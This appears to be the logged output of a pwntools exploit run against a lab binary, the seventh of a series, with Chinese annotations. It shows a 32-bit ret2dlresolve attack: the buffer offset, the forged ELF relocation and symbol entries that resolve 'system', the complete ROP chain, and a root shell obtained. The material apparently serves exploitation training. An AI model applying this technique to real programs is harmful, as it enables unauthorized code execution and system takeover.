@@ -1,0 +1,56 @@
+Warning: _curses.error: setupterm: could not find terminfo database
+
+Terminal features will not be available.  Consider setting TERM variable to your current terminal name (or xterm).
+
+====================================================================
+[7/7] ret2dlresolve —— 伪造 ELF 重定位项，让 ld.so 自己解析 system
+====================================================================
+[*] 目标二进制 : /lab/targets/ret2dlresolve
+[*] 保护情况   : RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+[*] PIE        : False
+[*] ebp - s    = 0x0000006c，填充 112 字节
+[*] 伪造数据放在 : 0x0804ce00  (.bss)
+[*] 数据长度     : 48 字节
+[*] reloc_arg    : 0x00004ad4
+
+[*] 动态链接相关的基址：
+      .rel.plt (DT_JMPREL) = 0x0804834c
+      .dynsym              = 0x08048210   (每项 16 字节)
+      .dynstr              = 0x08048290
+
+[*] 伪造的 Elf32_Rel（8 字节）：
+      地址     = 0x0804ce20   (= .rel.plt + reloc_arg)
+      r_offset = 0x0804ce00   (解析结果写回的地址)
+      r_info   = 0x0004c007 = (符号下标 1216 << 8) | 7(R_386_JUMP_SLOT)
+
+[*] 伪造的 Elf32_Sym（16 字节）：
+      地址     = 0x0804ce10   (= .dynsym + 1216 * 16)
+      st_name  = 0x00004b70   (相对 .dynstr 的偏移)
+      st_info  = 0x00000000, st_shndx = 0x00000000
+      符号名   = b'system'
+
+[*] 一致性校验：reloc_arg = 0x0804ce20 - 0x0804834c = 0x00004ad4   (pwntools 给出 0x00004ad4)
+[*] Loading gadgets for '/lab/targets/ret2dlresolve'
+[*] ROP 链 :
+    0x0000:        0x8049040 read(0, 0x804ce00)
+    0x0004:        0x804901b <adjust @0x14> add esp, 8; pop ebx; ret
+    0x0008:              0x0 arg0
+    0x000c:        0x804ce00 arg1
+    0x0010:          b'eaaa' <pad>
+    0x0014:        0x8049020 [plt_init] system(0x804ce28)
+    0x0018:           0x4ad4 [dlresolve index]
+    0x001c:          b'haaa' <return address>
+    0x0020:        0x804ce28 arg0
+[*] 第一阶段 payload 长度 = 148
+[x] Starting local process '/lab/targets/ret2dlresolve'
+[+] Starting local process '/lab/targets/ret2dlresolve': pid 171
+=== PWNED ===
+uid=0(root) gid=0(root) groups=0(root)
+/lab/exp
+
+[*] Stopped process '/lab/targets/ret2dlresolve' (pid 171)
+[exit=0] exp_ret2dlresolve
